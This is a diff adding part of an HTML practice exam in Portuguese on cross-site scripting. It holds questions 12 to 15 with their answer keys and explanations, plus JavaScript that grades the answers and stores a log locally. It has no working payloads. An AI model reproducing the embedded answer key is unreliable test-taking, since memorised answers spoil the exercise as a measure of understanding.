+        <label class="block"><input type="radio" name="q12" value="D"> D) Testar com uma tag de formatação simples só é válido para identificar XSS persistido, não podendo revelar XSS refletido.</label>
+        <label class="block"><input type="radio" name="q12" value="E"> E) A interpretação bem-sucedida de uma tag HTML simples garante automaticamente que a aplicação também é vulnerável à execução de JavaScript, sem exceção.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">Um valor que volta idêntico ao enviado, sem nenhuma tag interpretada, é comportamento normal — não prova nada (C é falso). A técnica de testar com uma tag inofensiva antes de um script funciona igualmente para revelar refletido ou persistido, dependendo de onde o teste é feito (D é falso). Interpretar HTML e conseguir executar JavaScript são evidências de graus diferentes — algumas defesas bloqueiam tags de script especificamente mas deixam passar outras tags, então uma não garante a outra automaticamente (E é falso). A opção B inverte a lógica da própria alternativa correta: a interpretação de uma tag inofensiva já é, por si só, indício de falha de encoding, não é preciso esperar por execução de script pra ter evidência.</div>
+    </div>
+
+    <!-- Q13 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q13" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 13 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q13" value="A"> A) A diferença central entre as três variantes de XSS não está em como o dado é tratado, mas em quem monta a página onde o payload roda: no refletido e no persistido, é o servidor que monta o HTML entregue ao cliente; no DOM-based, é o próprio código já carregado no navegador que monta o conteúdo, a partir de dados que ele mesmo obteve.</label>
+        <label class="block"><input type="radio" name="q13" value="B"> B) Nas três variantes de XSS, é sempre o servidor que monta o HTML final antes de qualquer execução de script no navegador.</label>
+        <label class="block"><input type="radio" name="q13" value="C"> C) A variante DOM-based só existe em aplicações que ainda dependem do servidor para gerar HTML novo a cada interação do usuário.</label>
+        <label class="block"><input type="radio" name="q13" value="D"> D) Numa arquitetura SPA (Single Page Application), o cliente recebe HTML novo do servidor a cada interação, nunca reaproveitando o que já foi carregado antes.</label>
+        <label class="block"><input type="radio" name="q13" value="E"> E) O critério que diferencia refletido, persistido e DOM-based é exclusivamente o tempo que o payload leva pra ser executado, não quem monta a página onde ele roda.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">É justamente o oposto: no DOM-based quem monta a página é o cliente, não o servidor (B é falso). DOM-based existe exatamente em aplicações client-side-heavy (SPA), não nas que dependem do servidor pra gerar HTML novo (C troca a condição). Numa SPA, o cliente recebe os recursos uma vez e depois só pede dados (JSON), reaproveitando o que já carregou — não pede HTML novo a cada interação (D inverte o modelo). O critério de distinção é "quem monta a página", não o tempo de execução (E é falso).</div>
+    </div>
+
+    <!-- Q14 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q14" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 14 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) A causa raiz do XSS está na validação de saída, não de entrada — mesmo que o servidor valide rigorosamente o que o usuário envia, a vulnerabilidade se confirma no momento em que esse dado volta ao navegador sem indicar que deve ser tratado como texto, não como código.</p>
+        <label><input type="radio" name="q14-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q14-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Valida a entrada não resolve nada se a saída não for codificada — o problema nasce no momento de devolver o dado ao cliente.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>B) Um campo de formulário que só aceita valores numéricos está automaticamente livre de qualquer risco de XSS relacionado a esse campo.</p>
+        <label><input type="radio" name="q14-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q14-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Tipagem restrita ajuda, mas não é garantia — se a validação for só no front-end, ou se o campo aceitar texto em algum outro caminho (parâmetro de URL, header), o risco continua existindo.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>C) Uma aplicação pode estar vulnerável a XSS mesmo sendo servida inteiramente por HTTPS, pois criptografia de transporte não impede a interpretação de um script malicioso pelo navegador.</p>
+        <label><input type="radio" name="q14-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q14-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">HTTPS protege o transporte contra interceptação, não decide o que o navegador faz com o conteúdo já recebido e decifrado.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>D) Uma aplicação está livre de risco de XSS refletido se exigir autenticação para acessar a funcionalidade vulnerável, já que o atacante precisaria estar logado para explorar a falha.</p>
+        <label><input type="radio" name="q14-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q14-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">O atacante não precisa de conta própria — só precisa que a VÍTIMA já autenticada siga o link malicioso; quem executa a requisição vulnerável é o navegador dela.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) Remover o formulário de busca da interface visual de uma aplicação não elimina uma vulnerabilidade de XSS refletido no parâmetro correspondente, se esse parâmetro ainda for processado normalmente quando enviado direto pela URL.</p>
+        <label><input type="radio" name="q14-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q14-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">A falha mora no processamento do parâmetro no servidor, não na existência do formulário — esconder a UI não remove o código vulnerável por trás dela.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+    <!-- Q15 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q15" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 15 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) Existem três variantes principais de XSS — refletido, persistido e DOM-based — e, em teoria, qualquer uma delas pode ocorrer numa aplicação que não trate corretamente a saída de dados não confiáveis.</p>
+        <label><input type="radio" name="q15-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q15-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">As três variantes compartilham a mesma causa raiz (falta de tratamento de saída), diferindo só em quem monta a página e como o payload chega até a vítima.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>B) XSS DOM-based depende sempre de um cabeçalho HTTP, como o Referer, para funcionar, nunca podendo usar um dado já presente na própria URL da página.</p>
+        <label><input type="radio" name="q15-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q15-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">É o contrário: uma fonte típica de DOM-based é um dado já disponível na própria URL da página, lido diretamente pelo JavaScript do cliente — não depende de nenhum header específico.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>C) Comando de sistema operacional e SQL são dois exemplos distintos de injeção do lado do servidor, cada um com seu próprio interpretador.</p>
+        <label><input type="radio" name="q15-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q15-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Cada tecnologia (SO, SQL) tem seu próprio interpretador sendo manipulado.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>D) HTML e JavaScript, quando considerados como vetor de injeção, são classificados como injeção do lado do servidor, pois é o servidor que gera a página inicialmente.</p>
+        <label><input type="radio" name="q15-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q15-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">São client-side: o que importa é quem EXECUTA o código (o navegador), não quem serviu a página originalmente.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) XML e SMTP são citados como exemplos de tecnologias que podem sofrer injeção de código do lado do servidor, caso o adversário consiga interferir na geração dinâmica desse conteúdo.</p>
+        <label><input type="radio" name="q15-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q15-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Ambos citados explicitamente na taxonomia de injeção server-side.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+    <div class="text-center pt-4">
+      <button type="button" id="submit-btn" class="bg-red-800 text-white px-8 py-3 rounded font-bold hover:bg-red-900">Entregar simulado</button>
+    </div>
+  </form>
+
+  <div id="result" class="hidden mt-8 border-t border-neutral-300 pt-6">
+    <p class="text-2xl font-bold" id="score-line"></p>
+    <p class="text-sm text-neutral-600 mt-1">As explicações de cada questão foram reveladas acima. Releia as que você errou antes de seguir pro próximo tópico.</p>
+  </div>
+
+  <div id="log-section" class="hidden mt-8 border-t border-neutral-300 pt-6">
+    <p class="font-bold mb-1">Registro de respostas</p>
+    <p class="text-sm text-neutral-600 mb-2">Copie esse texto e cole numa conversa comigo depois pra eu revisar onde você errou, ou salve a página (Cmd+S) pra manter isso gravado no próprio arquivo.</p>
+    <textarea id="log-text" readonly class="w-full border border-neutral-300 rounded p-2 h-72 font-mono text-xs bg-neutral-100"></textarea>
+    <div class="flex gap-3 mt-2">
+      <button type="button" id="copy-log-btn" class="bg-neutral-700 text-white px-4 py-2 rounded text-sm hover:bg-neutral-800">Copiar registro</button>
+      <button type="button" id="clear-log-btn" class="bg-red-600 text-white px-4 py-2 rounded text-sm hover:bg-red-700">Limpar respostas e recomeçar</button>
+    </div>
+  </div>
+
+</div>
+
+</div>
+
+<script>
+(function() {
+  var STORAGE_KEY = 'seginfo-simulado-tema-07-log';
+  var startBtn = document.getElementById('start-btn');
+  var preExam = document.getElementById('pre-exam');
+  var timerBar = document.getElementById('timer-bar');
+  var examForm = document.getElementById('exam-form');
+  var timerEl = document.getElementById('timer');
+  var submitBtn = document.getElementById('submit-btn');
+  var resultEl = document.getElementById('result');
+  var scoreLine = document.getElementById('score-line');
+  var logSection = document.getElementById('log-section');
+  var logText = document.getElementById('log-text');
+  var timerInterval = null;
+  var secondsLeft = 60 * 60;
+
+  document.addEventListener('mousedown', function(e) {
+    if (e.target && e.target.matches && e.target.matches('input[type=radio]')) {
+      e.target._wasChecked = e.target.checked;
+    }
+  });
+  document.addEventListener('click', function(e) {
+    if (e.target && e.target.matches && e.target.matches('input[type=radio]')) {
+      if (e.target._wasChecked) {
+        e.target.checked = false;
+      }
+    }
+  });
+
+  function formatTime(s) {
+    var m = Math.floor(s / 60);
+    var sec = s % 60;
+    return (m < 10 ? '0' : '') + m + ':' + (sec < 10 ? '0' : '') + sec;
+  }
+
+  function tick() {
+    secondsLeft -= 1;
+    timerEl.textContent = formatTime(Math.max(secondsLeft, 0));
+    if (secondsLeft <= 0) {
+      clearInterval(timerInterval);
+      grade();
+    }
+  }
+
+  startBtn.addEventListener('click', function() {
+    preExam.classList.add('hidden');
+    timerBar.classList.remove('hidden');
+    examForm.classList.remove('hidden');
+    timerInterval = setInterval(tick, 1000);
+  });
+
+  submitBtn.addEventListener('click', function() {
+    if (timerInterval) clearInterval(timerInterval);
+    grade();
+  });
+
+  function grade() {
+    var total = 0;
+    var earned = 0;
+    var logLines = [];
+    logLines.push('=== Simulado por Tema 07 — XSS — Segurança da Informação ===');
+    logLines.push('Preenchido em: ' + new Date().toLocaleString('pt-BR'));
+    logLines.push('');
+
+    document.querySelectorAll('.question').forEach(function(q) {
+      var type = q.dataset.type;
+      var weight = parseFloat(q.dataset.weight);
+      var titulo = q.querySelector('p.font-bold').textContent.trim();
+      logLines.push('--- ' + titulo + ' ---');
+      total += weight;
+      var exp = q.querySelector('.explanation');
+
+      if (type === 'mc') {
+        var correct = q.dataset.correct;
+        var name = q.querySelector('input[type=radio]').name;
+        var selected = q.querySelector('input[name="' + name + '"]:checked');
+        var chosen = selected ? selected.value : '(em branco)';
+        var got = (selected && selected.value === correct) ? weight : 0;
+        earned += got;
+        var expText = q.querySelector('.exp-text').textContent.trim();
+        logLines.push('Sua resposta: ' + chosen + ' | Gabarito: ' + correct + ' | ' + (got === weight ? 'CORRETO' : 'ERRADO') + ' (' + got.toFixed(2) + '/' + weight.toFixed(2) + ')');
+        if (exp) {
+          exp.classList.remove('hidden');
+          exp.innerHTML = (got === weight ? '<b class="text-green-700">Correto.</b> ' : '<b class="text-red-700">Incorreto.</b> ') +
+            'Alternativa certa: <b>' + correct + '</b>. Pontos obtidos: ' + got.toFixed(2) + ' / ' + weight.toFixed(2) + '. ' + expText;
+        }
+      }
+
+      if (type === 'vf') {
+        var items = q.querySelectorAll('.item');
+        var perItem = weight / items.length;
+        var anyWrong = false;
+        var gotItemsCount = 0;
+        var lines = [];
+        items.forEach(function(item, idx) {
+          var correctVal = item.dataset.correct;
+          var itemName = item.querySelector('input[type=radio]').name;
+          var selected = item.querySelector('input[name="' + itemName + '"]:checked');
+          var chosen = selected ? selected.value : '(em branco)';
+          var itemExp = item.querySelector('.item-exp').textContent.trim();
+          var status;
+          if (!selected) {
+            status = 'branco';
+          } else if (selected.value === correctVal) {
+            status = 'certo';
+            gotItemsCount++;
+          } else {
+            status = 'errado';
+            anyWrong = true;
+          }
+          lines.push(String.fromCharCode(65 + idx) + ') gabarito <b>' + correctVal + '</b> — sua resposta: ' + chosen +
+            ' — <span class="' + (status === 'certo' ? 'text-green-700' : (status === 'errado' ? 'text-red-700' : 'text-neutral-500')) + '">' + status + '</span><br><span class="text-neutral-500">' + itemExp + '</span>');
+          logLines.push('Item ' + String.fromCharCode(65 + idx) + ': sua resposta = ' + chosen + ' | gabarito = ' + correctVal + ' | ' + status.toUpperCase());
+        });
+        var gotQ = anyWrong ? 0 : (gotItemsCount / items.length) * weight;
+        earned += gotQ;
+        logLines.push('Total da questão: ' + gotQ.toFixed(2) + ' / ' + weight.toFixed(2) + (anyWrong ? ' (ZERADA — havia afirmação errada)' : ''));
+        if (exp) {
+          exp.classList.remove('hidden');
+          exp.innerHTML = lines.join('<br><br>') + '<br><br><b>Total da questão: ' + gotQ.toFixed(2) + ' / ' + weight.toFixed(2) + '</b>' +
+            (anyWrong ? ' — <span class="text-red-700">zerada, havia pelo menos uma afirmação marcada errada</span>.' : ' (nenhuma afirmação errada; itens em branco só custaram o próprio ponto).');
+        }
+      }
+
+      logLines.push('');
+    });
+
+    resultEl.classList.remove('hidden');
+    var grade10 = (earned / total) * 10;
+    scoreLine.textContent = 'Nota final: ' + grade10.toFixed(2) + ' / 10  (' + earned.toFixed(2) + ' de ' + total.toFixed(2) + ' pontos)';
+    resultEl.scrollIntoView({ behavior: 'smooth' });
+
+    logLines.push('=== Nota final: ' + grade10.toFixed(2) + ' / 10 (' + earned.toFixed(2) + ' de ' + total.toFixed(2) + ' pontos) ===');
+    var fullLog = logLines.join('\n');
+    logText.value = fullLog;
+    logSection.classList.remove('hidden');
+    try { localStorage.setItem(STORAGE_KEY, fullLog); } catch (e) {}
+  }
+
+  document.getElementById('copy-log-btn').addEventListener('click', function() {
+    function fallbackCopy() {
+      logText.focus();
+      logText.select();
+      try {
+        document.execCommand('copy');
+        alert('Registro copiado! Cole numa conversa comigo depois pra eu revisar.');
+      } catch (e) {
+        alert('Não consegui copiar automaticamente — o texto já está selecionado, use Cmd+C.');
+      }
+    }
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(logText.value).then(function() {
+        alert('Registro copiado! Cole numa conversa comigo depois pra eu revisar.');
+      }).catch(fallbackCopy);
+    } else {
+      fallbackCopy();
+    }
+  });
+
+  document.getElementById('clear-log-btn').addEventListener('click', function() {
+    if (!confirm('Isso vai limpar todas as respostas marcadas e o registro salvo. Continuar?')) return;
+    document.querySelectorAll('#exam-form input[type=radio]').forEach(function(r) { r.checked = false; });
+    document.querySelectorAll('.explanation').forEach(function(e) { e.classList.add('hidden'); e.innerHTML = ''; });
+    logText.value = '';
+    logSection.classList.add('hidden');
+    resultEl.classList.add('hidden');
+    try { localStorage.removeItem(STORAGE_KEY); } catch (e) {}
+    clearInterval(timerInterval);
+    secondsLeft = 60 * 60;
+    timerEl.textContent = formatTime(secondsLeft);
+    examForm.classList.add('hidden');
+    timerBar.classList.add('hidden');
+    preExam.classList.remove('hidden');
+  });
+
+  try {
+    var saved = localStorage.getItem(STORAGE_KEY);
+    if (saved) {
+      logText.value = saved;
+      logSection.classList.remove('hidden');
+    }
+  } catch (e) {}
+})();
+</script>
+
+</body>
+</html>
